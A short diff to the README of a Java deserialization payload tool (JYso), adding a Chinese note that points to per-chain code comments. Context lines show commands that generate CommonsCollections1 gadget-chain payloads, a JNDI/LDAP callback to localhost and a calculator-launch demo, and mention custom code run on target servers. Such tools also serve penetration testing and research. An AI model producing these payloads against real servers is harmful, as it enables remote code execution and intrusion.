@@ -532,6 +532,8 @@ java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'JD-ldap://127.0.0.1:1
 java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'open -a Calculator.app'
 ```
 
+更多使用可以看链子对应代码处的具体注释。
+
 # 1.6 任意自定义代码
 
 如果你不想使用本项目中提供的恶意逻辑，也不想执行命令，可以通过自定义代码的形式，自定义代码将会在目标服务器通过 ClassLoader
